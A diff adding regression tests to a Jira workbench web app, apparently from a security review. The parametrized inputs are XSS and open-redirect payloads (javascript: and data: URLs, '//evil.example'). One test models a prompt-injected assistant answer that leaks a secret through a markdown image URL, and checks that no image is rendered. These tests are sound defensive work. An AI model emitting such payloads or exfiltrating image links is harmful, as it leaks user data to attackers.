@@ -14,7 +14,12 @@ import jira_workbench.server
 import jira_workbench.service
 from jira_workbench.assistant import AssistantResult
 from jira_workbench.config import ProjectSettings, WorkbenchConfig
-from jira_workbench.metadata import load_component_settings, set_component_archived, write_project_registry
+from jira_workbench.metadata import (
+    add_local_board,
+    load_component_settings,
+    set_component_archived,
+    write_project_registry,
+)
 from jira_workbench.server import (
     BULK_EDIT_FORM_ID,
     ISSUE_KEY_PATTERN,
@@ -228,6 +233,33 @@ def test_get_item_reflects_local_shadow_edits(tmp_path: Path) -> None:
     response = client.get("/api/items/SAT-1")
 
     assert response.json()["issue"]["fields"]["summary"] == "Edited locally"
+
+
+def test_get_item_reflects_staged_comment_changes(tmp_path: Path) -> None:
+    # Regression (#52 review): the API returned shadow-merged fields but the raw
+    # comments.json, ignoring staged comment adds/edits/deletes the HTML page shows.
+    from jira_workbench.shadow import delete_comment, edit_comment
+    from jira_workbench.sync import find_existing_issue
+
+    client = _synced_client(tmp_path)
+    issue_dir = find_existing_issue(tmp_path / "components", "SAT-1").parent
+    write_json(
+        issue_dir / "comments.json",
+        {
+            "comments": [
+                {"id": "10", "body": "first", "created": "2026-01-01T00:00:00Z"},
+                {"id": "11", "body": "second", "created": "2026-01-02T00:00:00Z"},
+            ]
+        },
+    )
+    delete_comment(tmp_path, "SAT-1", "10")
+    edit_comment(tmp_path, "SAT-1", "11", "second, edited")
+    add_comment(tmp_path, "SAT-1", "staged reply")
+
+    comments = client.get("/api/items/SAT-1").json()["comments"]
+
+    states = {row["body"]: row["state"] for row in comments}
+    assert states == {"first": "pending-delete", "second, edited": "edited", "staged reply": "local-new"}
 
 
 def test_get_item_not_found_returns_404(tmp_path: Path) -> None:
@@ -782,6 +814,28 @@ def test_items_page_status_change_redirects_back_to_the_list(tmp_path: Path) -> 
     assert response.headers["location"].startswith("/?project=SAT&")
 
 
+@pytest.mark.parametrize("return_to", ["//evil.example/", "https://evil.example/", "/\\evil.example", "javascript:alert(1)"])
+@pytest.mark.parametrize(
+    ("path", "data", "fallback"),
+    [
+        ("/items/SAT-1/fields", {"field": "priority", "value": "High"}, "/items/SAT-1?"),
+        ("/items/SAT-1/status", {"status": "In Progress"}, "/items/SAT-1?"),
+        ("/items/push-all", {}, "/?"),
+    ],
+)
+def test_write_routes_ignore_a_non_local_return_to(
+    tmp_path: Path, path: str, data: dict[str, str], fallback: str, return_to: str
+) -> None:
+    # return_to is request-supplied; redirecting to it unchecked is an open
+    # redirect. Only a local path is followed, otherwise the route's own default.
+    client = _synced_client(tmp_path)
+
+    response = client.post(path, data={**data, "return_to": return_to}, follow_redirects=False)
+
+    assert response.status_code == 303
+    assert response.headers["location"].startswith(fallback)
+
+
 def test_items_page_field_edit_without_return_to_still_goes_to_detail(tmp_path: Path) -> None:
     # The Detail page's own forms never send return_to -- must keep
     # redirecting there, unchanged, when the field is absent.
@@ -1146,6 +1200,29 @@ def test_item_detail_page_ships_icon_select_script_only_when_needed(tmp_path: Pa
     read_only_response = client.get("/items/SAT-1")
     assert "<script>" not in read_only_response.text
     assert "function jiraWbIconToggle" not in read_only_response.text
+
+
+def test_item_detail_page_read_only_renders_adf_description_as_text(tmp_path: Path) -> None:
+    # Regression (#53 review): the read-only branch used display_name, which
+    # serialized an ADF description dict to raw JSON.
+    client = _synced_client(tmp_path)
+    write_project_registry(tmp_path, (ProjectSettings(key="SAT", read_only=True),))
+    path = tmp_path / "components/api-team/SAT-1/issue.json"
+    issue = read_json(path)
+    issue["fields"]["description"] = {
+        "type": "doc",
+        "version": 1,
+        "content": [{"type": "paragraph", "content": [{"type": "text", "text": "Hello ADF"}]}],
+    }
+    write_json(path, issue)
+
+    response = client.get("/items/SAT-1")
+
+    description = re.search(r'class="detail-description[^"]*".*?<pre>(.*?)</pre>', response.text, re.S)
+    assert description is not None
+    assert "Hello ADF" in description.group(1)
+    assert "&quot;type&quot;" not in description.group(1)
+    assert '"type": "doc"' not in response.text
 
 
 def test_item_detail_page_priority_dropdown_uses_the_same_svg_icons_as_the_items_list(tmp_path: Path) -> None:
@@ -1580,6 +1657,67 @@ def test_post_item_status_change_with_resolution_on_a_done_status(tmp_path: Path
     assert shadow["statusChange"] == {"resolution": "Fixed"}
 
 
+def _write_review_status_in_two_projects(tmp_path: Path, sat_category: str, oth_category: str) -> None:
+    # "Review" is Done in one project's workflow and in progress in the
+    # other's -- the shape a global status->category map gets wrong.
+    sat_path = tmp_path / "components/api-team/SAT-1/issue.json"
+    sat = read_json(sat_path)
+    sat["fields"]["status"] = {"name": "Review", "statusCategory": {"key": sat_category}}
+    write_json(sat_path, sat)
+    oth = json.loads(json.dumps(sat))
+    oth["key"] = "OTH-1"
+    oth["fields"]["project"] = {"key": "OTH"}
+    oth["fields"]["status"] = {"name": "Review", "statusCategory": {"key": oth_category}}
+    write_json(tmp_path / "components/api-team/OTH-1/issue.json", oth)
+    build_manifest(tmp_path)
+
+
+# Both orientations, so the result cannot depend on which project's row a
+# global map would happen to keep.
+_TWO_PROJECT_REVIEW_CATEGORIES = [("done", "indeterminate"), ("indeterminate", "done")]
+
+
+@pytest.mark.parametrize(("sat_category", "oth_category"), _TWO_PROJECT_REVIEW_CATEGORIES)
+@pytest.mark.parametrize("route", ["single", "bulk"])
+def test_post_status_resolution_uses_the_issues_own_project_category(
+    tmp_path: Path, sat_category: str, oth_category: str, route: str
+) -> None:
+    # Regression (#53 review): the status->category map was global.
+    client = _synced_client(tmp_path)
+    _write_review_status_in_two_projects(tmp_path, sat_category, oth_category)
+
+    for key in ("SAT-1", "OTH-1"):
+        if route == "single":
+            response = client.post(
+                f"/items/{key}/status", data={"status": "Review", "resolution": "Fixed"}, follow_redirects=False
+            )
+        else:
+            response = client.post(
+                "/items/bulk-fields",
+                data={"keys": [key], "bulk_field": "status", "status_value": "Review", "resolution": "Fixed"},
+                follow_redirects=False,
+            )
+        assert response.status_code == 303
+
+    for key, category in {"SAT-1": sat_category, "OTH-1": oth_category}.items():
+        status_change = load_shadow(tmp_path, key).get("statusChange") or {}
+        assert status_change.get("resolution") == ("Fixed" if category == "done" else None), key
+
+
+@pytest.mark.parametrize(("sat_category", "oth_category"), _TWO_PROJECT_REVIEW_CATEGORIES)
+def test_item_detail_status_widget_marks_done_by_the_issues_own_project(
+    tmp_path: Path, sat_category: str, oth_category: str
+) -> None:
+    client = _synced_client(tmp_path)
+    _write_review_status_in_two_projects(tmp_path, sat_category, oth_category)
+
+    for key, category in {"SAT-1": sat_category, "OTH-1": oth_category}.items():
+        page = client.get(f"/items/{key}").text
+        done_attr = re.search(r'data-done="([^"]*)"', page)
+        assert done_attr is not None, key
+        assert ("Review" in json.loads(html.unescape(done_attr.group(1)))) == (category == "done"), key
+
+
 def test_post_item_status_change_to_non_done_status_clears_stale_resolution(tmp_path: Path) -> None:
     # Deliberate fix over the TUI's own _edit_status, which only clears a
     # resolution when a new one is given -- moving off a done status must
@@ -1921,6 +2059,24 @@ def test_post_item_push_succeeds_and_clears_the_shadow(tmp_path: Path, monkeypat
     assert push_client.update_calls
 
 
+def test_post_item_push_refuses_a_field_shadow_once_the_project_is_read_only(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # Regression (#53 review, #11): staged while writable, then marked read-only.
+    client = _synced_client(tmp_path, _pushable_config())
+    set_field(tmp_path, "SAT-1", "summary", "Edited via web")
+    write_project_registry(tmp_path, (ProjectSettings(key="SAT", read_only=True),))
+    push_client = PushJiraClient(updated="2026-07-20T00:00:01.000+0000")
+    monkeypatch.setattr(jira_workbench.service, "jira_api_client", lambda _config: push_client)
+
+    response = client.post("/items/SAT-1/push", follow_redirects=False)
+
+    assert response.status_code == 303
+    assert "flash_kind=error" in response.headers["location"]
+    assert push_client.update_calls == []
+    assert load_shadow(tmp_path, "SAT-1")["fields"] == {"summary": "Edited via web"}
+
+
 def test_post_item_push_without_jira_credentials_flashes_an_error(tmp_path: Path) -> None:
     client = _synced_client(tmp_path)
     set_field(tmp_path, "SAT-1", "summary", "Edited")
@@ -2075,6 +2231,26 @@ def test_push_review_page_back_link_uses_return_to(tmp_path: Path) -> None:
     assert 'name="return_to" value="/?project=SAT"' in response.text
 
 
+@pytest.mark.parametrize(
+    "return_to",
+    ["javascript:alert(1)", "data:text/html,x", "//evil.example", "/\\evil.example", " javascript:alert(1)"],
+)
+def test_push_review_page_back_link_ignores_a_non_local_return_to(tmp_path: Path, return_to: str) -> None:
+    # The "Back to items" href is request-supplied; a scheme or a
+    # protocol-relative URL there would run script / leave the origin on
+    # click, so only a local path is honoured.
+    client = _synced_client(tmp_path)
+    set_field(tmp_path, "SAT-1", "summary", "Edited")
+
+    response = client.get("/items/push-review", params={"return_to": return_to})
+
+    assert '<a href="/">Back to items</a>' in response.text
+    assert 'name="return_to" value="/"' in response.text
+    assert "evil.example" not in response.text
+    assert "javascript:" not in response.text
+    assert "data:text" not in response.text
+
+
 def test_post_push_all_modified_pushes_every_shadow_and_clears_them(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -2168,6 +2344,45 @@ def test_write_route_allows_same_origin_referer(tmp_path: Path) -> None:
         headers={"Referer": "http://testserver/items/SAT-1"},
         follow_redirects=False,
     )
+
+    assert response.status_code == 303
+
+
+@pytest.mark.parametrize(
+    "origin",
+    ["http://testserver:3000", "https://testserver", "https://testserver:8443", "null", "not a url"],
+)
+def test_write_route_rejects_other_port_scheme_or_opaque_origin(tmp_path: Path, origin: str) -> None:
+    # Same hostname is not same origin: a page on another local port or
+    # scheme, or an opaque ``Origin: null``, must not pass the check.
+    client = _synced_client(tmp_path)
+
+    response = client.post(
+        "/items/SAT-1/revert",
+        headers={"Origin": origin},
+        follow_redirects=False,
+    )
+
+    assert response.status_code == 403
+
+
+@pytest.mark.parametrize("origin", ["http://testserver", "http://testserver:80", "HTTP://TestServer"])
+def test_write_route_allows_exact_same_origin(tmp_path: Path, origin: str) -> None:
+    client = _synced_client(tmp_path)
+
+    response = client.post(
+        "/items/SAT-1/revert",
+        headers={"Origin": origin},
+        follow_redirects=False,
+    )
+
+    assert response.status_code == 303
+
+
+def test_write_route_allows_requests_without_origin_or_referer(tmp_path: Path) -> None:
+    client = _synced_client(tmp_path)
+
+    response = client.post("/items/SAT-1/revert", follow_redirects=False)
 
     assert response.status_code == 303
 
@@ -2426,7 +2641,7 @@ def test_post_item_board_position_ranks_after_when_dropped_below_a_row(
         (
             "put",
             "rest/agile/1.0/issue/rank",
-            {"issues": ["SAT-1"], "rankAfterIssue": "SAT-3", "rankCustomFieldId": "customfield_10019"},
+            {"issues": ["SAT-1"], "rankAfterIssue": "SAT-3", "rankCustomFieldId": 10019},
         )
     ]
     board = read_json(tmp_path / "meta/SAT/boards.json")["boards"][0]
@@ -2464,12 +2679,43 @@ def test_post_item_board_position_moves_scope_and_ranks(tmp_path: Path, monkeypa
     assert response.status_code == 200
     assert response.json() == {"ok": True}
     assert fake.move_calls == [("board", "rest/agile/1.0/board/32/issue", {"issues": ["SAT-1"]})]
-    assert fake.rank_calls == [(("SAT-1",), "SAT-2", "customfield_10019")]
+    assert fake.rank_calls == [(("SAT-1",), "SAT-2", 10019)]
 
     cache = read_json(tmp_path / "meta/SAT/boards.json")
     board = cache["boards"][0]
     assert board["backlogKeys"] == []
     assert board["boardKeys"] == ["SAT-1", "SAT-2"]
+
+
+def test_post_item_board_position_records_a_successful_move_when_ranking_fails(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # Jira has already moved the issue when the rank step raises; the cache
+    # must follow the move, or the page reload shows it in its old section
+    # until the next board metadata refresh.
+    class RankFailsJiraClient(BoardPositionJiraClient):
+        def update_rank(self, issues_to_rank: list, rank_before: str, customfield_number: str) -> None:
+            raise RuntimeError("rank boom")
+
+    client = _synced_client(tmp_path, _pushable_config())
+    _write_position_board_cache(tmp_path, backlog_keys=["SAT-1"], board_keys=["SAT-2"])
+    fake = RankFailsJiraClient()
+    monkeypatch.setattr(jira_workbench.service, "jira_api_client", lambda _config: fake)
+
+    response = client.post(
+        "/items/SAT-1/board-position",
+        data={"project": "SAT", "board": "SAT board", "target_scope": "active", "before_key": "SAT-2"},
+    )
+
+    body = response.json()
+    assert body["ok"] is False
+    assert "rank" in body["error"]
+    assert "rank boom" in body["error"]
+    assert "moved" in body["error"]
+    assert fake.move_calls == [("board", "rest/agile/1.0/board/32/issue", {"issues": ["SAT-1"]})]
+    board = read_json(tmp_path / "meta/SAT/boards.json")["boards"][0]
+    assert board["backlogKeys"] == []
+    assert "SAT-1" in board["boardKeys"]
 
 
 def test_post_item_board_position_rank_only_when_scope_unchanged(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
@@ -2488,7 +2734,7 @@ def test_post_item_board_position_rank_only_when_scope_unchanged(tmp_path: Path,
     # Already "active" (present in boardKeys, absent from backlogKeys) --
     # no move call, only a rank call.
     assert fake.move_calls == []
-    assert fake.rank_calls == [(("SAT-1",), "SAT-2", "customfield_10019")]
+    assert fake.rank_calls == [(("SAT-1",), "SAT-2", 10019)]
 
 
 def test_post_item_board_position_returns_error_json_when_board_not_found(
@@ -2594,6 +2840,29 @@ def test_post_new_issue_creates_and_redirects_to_the_new_key(tmp_path: Path, mon
     assert create_client.created_fields["priority"] == {"name": "High"}
 
 
+def test_post_new_issue_sends_the_current_users_account_id_as_reporter(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # Regression (#53 review): the form defaults the reporter to the current
+    # user's display name, and user_payload sent that name as the accountId
+    # when no synced issue carried the user's accountId.
+    client = _synced_client(tmp_path, _pushable_config())
+    create_client = CreateIssueJiraClient({"Task": {"summary": {}, "description": {}, "reporter": {}}})
+    monkeypatch.setattr(jira_workbench.service, "jira_api_client", lambda _config: create_client)
+
+    page = client.get("/items/new", params={"project": "SAT", "type": "Task"})
+    assert "Serge Colle" in page.text
+
+    response = client.post(
+        "/items/new",
+        data={"project": "SAT", "type": "Task", "summary": "s", "description": "d", "reporter": "Serge Colle"},
+        follow_redirects=False,
+    )
+
+    assert response.status_code == 303
+    assert create_client.created_fields["reporter"] == {"accountId": "acc-1"}
+
+
 def test_post_new_issue_returns_to_the_list_when_return_to_is_given(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -2652,6 +2921,43 @@ def test_post_new_issue_warns_when_the_created_item_does_not_match_the_list_filt
     list_response = client.get(location, follow_redirects=False)
     assert 'class="flash flash-warning"' in list_response.text
     assert '<a href="/items/SAT-999">' in list_response.text
+
+
+@pytest.mark.parametrize(
+    "flash_href",
+    [
+        "javascript:alert(1)",
+        "JavaScript:alert(1)",
+        "data:text/html,<script>alert(1)</script>",
+        "vbscript:msgbox(1)",
+        "//evil.example",
+        "/\\evil.example",
+        "/\t/evil.example",
+        " javascript:alert(1)",
+        "\x01javascript:alert(1)",
+        "https://evil.example/",
+    ],
+)
+def test_items_page_flash_link_is_dropped_for_a_non_local_href(tmp_path: Path, flash_href: str) -> None:
+    # flash_href comes straight from the query string; HTML escaping keeps
+    # the attribute intact but not the URL's scheme, so a crafted link
+    # could run script in the workbench origin on click. The message
+    # still shows, just without the link.
+    client = _synced_client(tmp_path)
+
+    response = client.get("/", params={"flash": "Open details", "flash_kind": "warning", "flash_href": flash_href})
+
+    assert '<p class="flash flash-warning">Open details</p>' in response.text
+    assert f'href="{html.escape(flash_href)}"' not in response.text
+    assert "evil.example" not in response.text
+
+
+def test_items_page_flash_link_keeps_a_local_path(tmp_path: Path) -> None:
+    client = _synced_client(tmp_path)
+
+    response = client.get("/", params={"flash": "Open details", "flash_href": "/items/SAT-1?tab=comments"})
+
+    assert '<a href="/items/SAT-1?tab=comments">Open details</a>' in response.text
 
 
 def test_new_issue_page_return_to_round_trips_through_a_type_change_reload(
@@ -4505,6 +4811,24 @@ def test_items_page_bottom_fab_shown_outside_sections_mode(tmp_path: Path) -> No
     assert 'class="new-issue-fab"' in response.text
 
 
+def test_items_page_local_board_has_no_movable_sections(tmp_path: Path) -> None:
+    # Regression (#53 review): a configured local board enabled the
+    # Active/Backlog sections, draggable rows and scoped "+" links, but
+    # every move fails since only cached Jira boards can be moved on.
+    client = _synced_client(tmp_path, _pushable_config())
+    add_local_board(tmp_path, "Mine", {}, None)
+
+    response = client.get("/", params={"board": "Mine"})
+
+    assert response.status_code == 200
+    assert "SAT-1" in response.text
+    assert 'class="swimlane-header section-header"' not in response.text
+    assert 'draggable="true" ondragstart' not in response.text
+    assert "target_scope=" not in response.text
+    assert "jiraWbDrop" not in response.text
+    assert 'class="new-issue-fab"' in response.text
+
+
 def test_items_page_board_dropdown_lists_active_boards(tmp_path: Path) -> None:
     write_json(
         tmp_path / "meta/boards.json",
@@ -4654,6 +4978,21 @@ def test_items_page_filter_form_has_save_and_reset_actions(tmp_path: Path) -> No
     assert '<button type="submit" formmethod="post" formaction="/save-filter"' in response.text
     assert '<a href="/" class="button-link"' in response.text
     assert ">Reset to saved default filter</a>" in response.text
+
+
+def test_items_page_filters_offer_values_set_only_by_a_local_shadow(tmp_path: Path) -> None:
+    # The index stores un-shadowed values; the Status/Component checklists are built from its
+    # counts, so a value that only a local shadow uses must still be offered (and counted under
+    # it). The component comes from SAT's own component field (customfield_10071).
+    client = _synced_client(tmp_path)
+    set_field(tmp_path, "SAT-1", "status", "Blocked")
+    set_field(tmp_path, "SAT-2", "customfield_10071", {"value": "Shadow Team"})
+
+    response = client.get("/", params={"active": "0"})
+
+    assert re.search(r'name="status" value="Blocked">\s*Blocked<span class="count">1</span>', response.text)
+    assert re.search(r'name="status" value="Open">\s*Open<span class="count">1</span>', response.text)
+    assert re.search(r'name="component" value="Shadow Team">\s*Shadow Team<span class="count">1</span>', response.text)
 
 
 def test_items_page_priority_icon_uses_jira_style_red_chevrons_for_highest(tmp_path: Path) -> None:
@@ -5582,6 +5921,26 @@ def test_items_page_status_component_assignee_options_scoped_to_selected_board(t
         assert plat_value not in checklist
 
 
+def test_items_page_board_scoped_options_include_freshdesk_items_on_a_mixed_local_board(tmp_path: Path) -> None:
+    # A local board can hold Jira issues and Freshdesk tickets together;
+    # with no Project checkbox ticked, the board's projects must be
+    # gathered from every source, or the Freshdesk tickets' own values
+    # (here the "Closed" status) vanish from the filter options.
+    client = _synced_client_with_freshdesk(tmp_path, tickets={1: _ticket(1, status=5)})
+    add_response = client.post(
+        "/meta/boards/add",
+        data={"project": "SAT", "name": "Mixed board", "board_project": "SAT,FRESHDESK"},
+        follow_redirects=False,
+    )
+    assert add_response.status_code == 303
+
+    response = client.get("/", params={"active": "0", "board": "Mixed board"})
+
+    assert "FD-1" in response.text
+    assert "SAT-1" in response.text
+    assert 'value="Closed"' in _field_checklist(response.text, "Status")
+
+
 def _write_two_assignee_issues(tmp_path: Path) -> None:
     write_json(
         tmp_path / "components/helm-chart/SAT-1/issue.json",
@@ -6183,6 +6542,44 @@ def test_post_assistant_follow_up_passes_the_resume_id_and_appends_the_transcrip
     assert "answer to: second question" in response.text
 
 
+@pytest.mark.parametrize("failure", ["error", "raise"])
+def test_post_assistant_failed_resumed_turn_keeps_the_engine_session(tmp_path: Path, monkeypatch, failure: str) -> None:
+    # Regression (#53 review): a resumed turn's new entry started with
+    # engine_session_id None and only success set it, so after a failed
+    # resumed turn the next question started a fresh engine session.
+    monkeypatch.setattr(jira_workbench.server.threading, "Thread", _SyncThread)
+    calls = []
+    mode = {"value": "ok"}
+
+    def fake_ask(engine, jira_dir, question, *, resume_id=None, on_step=None):
+        calls.append((question, resume_id))
+        if mode["value"] == "error":
+            return AssistantResult(engine=engine, answer="", error="rate limited", session_id=None, duration_seconds=0.0)
+        if mode["value"] == "raise":
+            raise RuntimeError("engine crashed")
+        return AssistantResult(engine=engine, answer=f"answer to: {question}", error=None, session_id="sess-1", duration_seconds=1.0)
+
+    monkeypatch.setattr(jira_workbench.server, "assistant_ask_streaming", fake_ask)
+    client = TestClient(create_app(tmp_path, WorkbenchConfig()))
+
+    first = client.post("/assistant", data={"engine": "claude", "question": "q1"}, follow_redirects=False)
+    mode["value"] = failure
+    second = client.post(
+        "/assistant",
+        data={"engine": "claude", "question": "q2", "conversation": _conversation_id_from_location(first.headers["location"])},
+        follow_redirects=False,
+    )
+    failed_conversation = _conversation_id_from_location(second.headers["location"])
+    assert jira_workbench.server._load_assistant_conversations(tmp_path)[failed_conversation]["engine_session_id"] == "sess-1"
+
+    mode["value"] = "ok"
+    client.post(
+        "/assistant", data={"engine": "claude", "question": "q3", "conversation": failed_conversation}, follow_redirects=False
+    )
+
+    assert calls == [("q1", None), ("q2", "sess-1"), ("q3", "sess-1")]
+
+
 def test_post_assistant_switching_engine_starts_a_fresh_conversation(tmp_path: Path, monkeypatch) -> None:
     monkeypatch.setattr(jira_workbench.server.threading, "Thread", _SyncThread)
     calls = []
@@ -6326,6 +6723,43 @@ def test_post_assistant_escapes_html_looking_text_in_the_answer_instead_of_rende
     assert "&lt;script&gt;" in response.text
 
 
+def test_post_assistant_does_not_render_images_from_the_answer(tmp_path: Path, monkeypatch) -> None:
+    # Regression (#53 review): a prompt-injected answer containing
+    # ![x](https://evil/?d=SECRET) rendered as an <img>, so the browser
+    # fetched the attacker URL with no click.
+    monkeypatch.setattr(jira_workbench.server.threading, "Thread", _SyncThread)
+    answer = "Done. ![x](https://evil.example/?d=SECRET) and ![y][ref]\n\n[ref]: https://evil.example/ref"
+    monkeypatch.setattr(
+        jira_workbench.server,
+        "assistant_ask_streaming",
+        lambda engine, jira_dir, question, *, resume_id=None, on_step=None: AssistantResult(
+            engine=engine, answer=answer, error=None, session_id="sess-1", duration_seconds=1.0
+        ),
+    )
+    client = TestClient(create_app(tmp_path, WorkbenchConfig()))
+
+    post_response = client.post("/assistant", data={"engine": "claude", "question": "q"}, follow_redirects=False)
+    response = client.get(post_response.headers["location"])
+
+    assert "<img" not in response.text
+    assert '<a href="https://evil.example/?d=SECRET">x</a>' in response.text
+    assert response.headers["content-security-policy"] == "img-src 'self'"
+
+
+def test_assistant_page_sends_an_image_restricting_csp_but_other_pages_do_not(tmp_path: Path) -> None:
+    # Other pages show assignee avatars from Jira's avatar hosts, so the
+    # img-src restriction is scoped to the Assistant page.
+    client = TestClient(create_app(tmp_path, WorkbenchConfig()))
+
+    assistant = client.get("/assistant")
+    assert assistant.status_code == 200
+    assert assistant.headers["content-security-policy"] == "img-src 'self'"
+
+    index = client.get("/")
+    assert index.status_code == 200
+    assert "content-security-policy" not in index.headers
+
+
 def test_assistant_conversations_survive_a_server_restart(tmp_path: Path, monkeypatch) -> None:
     monkeypatch.setattr(jira_workbench.server.threading, "Thread", _SyncThread)
     monkeypatch.setattr(
@@ -6413,6 +6847,124 @@ def test_load_assistant_conversations_degrades_gracefully_when_file_is_missing_o
     }
 
 
+def test_save_assistant_conversations_holds_the_lock_against_a_concurrent_insert(tmp_path: Path) -> None:
+    # Regression (#53 review): saving iterated the shared dict with no lock
+    # while a request thread could insert into it -> "dictionary changed
+    # size during iteration" in the background thread.
+    lock = threading.Lock()
+    inserter_blocked = []
+
+    class InsertingDuringIteration(dict):
+        def items(self):
+            iterator = iter(super().items())
+            yield next(iterator)
+
+            def insert() -> None:
+                with lock:
+                    self["inserted"] = {"engine": "claude", "turns": [], "engine_session_id": None}
+
+            inserter = threading.Thread(target=insert)
+            inserter.start()
+            inserter.join(timeout=0.2)
+            inserter_blocked.append(inserter.is_alive())
+            yield from iterator
+            self.inserter = inserter
+
+    conversations = InsertingDuringIteration(
+        {str(i): {"engine": "claude", "turns": [], "engine_session_id": None} for i in range(3)}
+    )
+    jira_workbench.server._save_assistant_conversations(tmp_path, conversations, lock)
+    conversations.inserter.join(timeout=2)
+
+    assert inserter_blocked == [True]
+    assert set(jira_workbench.server._load_assistant_conversations(tmp_path)) == {"0", "1", "2"}
+    assert "inserted" in conversations
+
+
+def test_post_assistant_inserts_the_conversation_under_the_save_lock(tmp_path: Path, monkeypatch) -> None:
+    monkeypatch.setattr(jira_workbench.server.threading, "Thread", _SyncThread)
+    monkeypatch.setattr(
+        jira_workbench.server,
+        "assistant_ask_streaming",
+        lambda engine, jira_dir, question, *, resume_id=None, on_step=None: AssistantResult(
+            engine=engine, answer="a", error=None, session_id="sess-1", duration_seconds=1.0
+        ),
+    )
+    real_save = jira_workbench.server._save_assistant_conversations
+    acquisitions = []
+
+    class CountingLock:
+        def __init__(self, inner) -> None:
+            self.inner = inner
+
+        def __enter__(self):
+            acquisitions.append("acquire")
+            return self.inner.__enter__()
+
+        def __exit__(self, *exc):
+            return self.inner.__exit__(*exc)
+
+    def save_with_counting_lock(jira_dir, conversations, lock):
+        if not isinstance(lock, CountingLock):
+            raise AssertionError("post_assistant must pass the lock it inserted under")
+        real_save(jira_dir, conversations, lock)
+
+    real_lock = threading.Lock
+    monkeypatch.setattr(jira_workbench.server.threading, "Lock", lambda: CountingLock(real_lock()))
+    app = create_app(tmp_path, WorkbenchConfig())
+    monkeypatch.setattr(jira_workbench.server.threading, "Lock", real_lock)
+    monkeypatch.setattr(jira_workbench.server, "_save_assistant_conversations", save_with_counting_lock)
+    client = TestClient(app)
+
+    client.post("/assistant", data={"engine": "claude", "question": "q"}, follow_redirects=False)
+
+    # Once for the insert in the request thread, once for the save.
+    assert acquisitions == ["acquire", "acquire"]
+
+
+def test_save_assistant_conversations_failed_write_keeps_the_previous_file(tmp_path: Path, monkeypatch) -> None:
+    # Regression (#53 review): the history was rewritten with a truncating
+    # write_text, so a failed or interrupted write lost every conversation.
+    import errno
+    import io
+
+    lock = threading.Lock()
+    good = {"c1": {"engine": "claude", "turns": [{"question": "q", "answer": "a"}], "engine_session_id": "sess-1"}}
+    jira_workbench.server._save_assistant_conversations(tmp_path, good, lock)
+    before = (tmp_path / "assistant_conversations.json").read_text(encoding="utf-8")
+
+    real_open = io.open
+
+    class DiskFullFile:
+        def __init__(self, handle) -> None:
+            self.handle = handle
+
+        def write(self, data: str) -> int:
+            self.handle.write(data[: len(data) // 2])
+            raise OSError(errno.ENOSPC, "No space left on device")
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *exc):
+            self.handle.close()
+            return False
+
+    def disk_full_open(file, mode="r", *args, **kwargs):
+        handle = real_open(file, mode, *args, **kwargs)
+        return DiskFullFile(handle) if "w" in mode else handle
+
+    monkeypatch.setattr(io, "open", disk_full_open)
+    bigger = {**good, "c2": {"engine": "claude", "turns": [{"question": "q2", "answer": "a2"}], "engine_session_id": None}}
+    with pytest.raises(OSError):
+        jira_workbench.server._save_assistant_conversations(tmp_path, bigger, lock)
+    monkeypatch.setattr(io, "open", real_open)
+
+    assert (tmp_path / "assistant_conversations.json").read_text(encoding="utf-8") == before
+    assert set(jira_workbench.server._load_assistant_conversations(tmp_path)) == {"c1"}
+    assert [p.name for p in tmp_path.iterdir()] == ["assistant_conversations.json"]
+
+
 def test_assistant_conversation_with_an_errored_turn_still_persists_its_prior_history(tmp_path: Path, monkeypatch) -> None:
     monkeypatch.setattr(jira_workbench.server.threading, "Thread", _SyncThread)
     monkeypatch.setattr(
@@ -6496,6 +7048,31 @@ def test_post_item_board_position_refuses_read_only_projects(
     assert read_json(tmp_path / "meta/SAT/boards.json")["boards"][0]["backlogKeys"] == ["SAT-1"]
 
 
+def test_post_item_board_position_derives_project_from_the_issue(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # Regression (#53 review): the route trusted the submitted project, so a
+    # read-only SAT issue could be moved/ranked by naming a writable OTH
+    # project with a valid board.
+    client = _synced_client(tmp_path, _pushable_config())
+    _write_position_board_cache(tmp_path, board_keys=["SAT-1"])
+    write_json(
+        tmp_path / "meta/OTH/boards.json",
+        {"project": "OTH", "boards": [{"id": 99, "name": "OTH board", "backlogKeys": [], "boardKeys": []}]},
+    )
+    write_project_registry(tmp_path, (ProjectSettings(key="SAT", read_only=True), ProjectSettings(key="OTH")))
+    fake = BoardPositionJiraClient()
+    monkeypatch.setattr(jira_workbench.service, "jira_api_client", lambda _config: fake)
+
+    response = client.post(
+        "/items/SAT-1/board-position",
+        data={"project": "OTH", "board": "OTH board", "target_scope": "backlog", "before_key": "SAT-2"},
+    )
+
+    assert response.json()["ok"] is False
+    assert fake.move_calls == [] and fake.rank_calls == []
+
+
 def test_post_meta_label_rename_only_touches_the_selected_project(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -6576,3 +7153,21 @@ def test_matches_field_assigned_sentinel_only_applies_to_assignee() -> None:
     assert matches_field({"assignee": "Al Baker"}, "assignee", ["(assigned)"])
     assert not matches_field({"assignee": ""}, "assignee", ["(assigned)"])
     assert not matches_field({"status": "Open"}, "status", ["(assigned)"])
+
+
+def test_post_new_issue_resolves_assignee_from_target_projects_roster(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    client = _synced_client(tmp_path, _pushable_config())
+    create_client = CreateIssueJiraClient({'Task': {'summary': {}, 'description': {}, 'assignee': {}}})
+    monkeypatch.setattr(jira_workbench.service, 'jira_api_client', lambda _config: create_client)
+    for project, account_id in [('AAA', 'other-id'), ('SAT', 'target-id')]:
+        write_json(tmp_path / f'meta/{project}/assignees.json', {
+            'assignees': [{'accountId': account_id, 'displayName': 'Same Name'}],
+        })
+    response = client.post('/items/new', data={
+        'project': 'SAT', 'type': 'Task', 'summary': 'Example', 'description': 'Synthetic',
+        'assignee': 'Same Name',
+    }, follow_redirects=False)
+    assert response.status_code == 303
+    assert create_client.created_fields['assignee'] == {'accountId': 'target-id'}
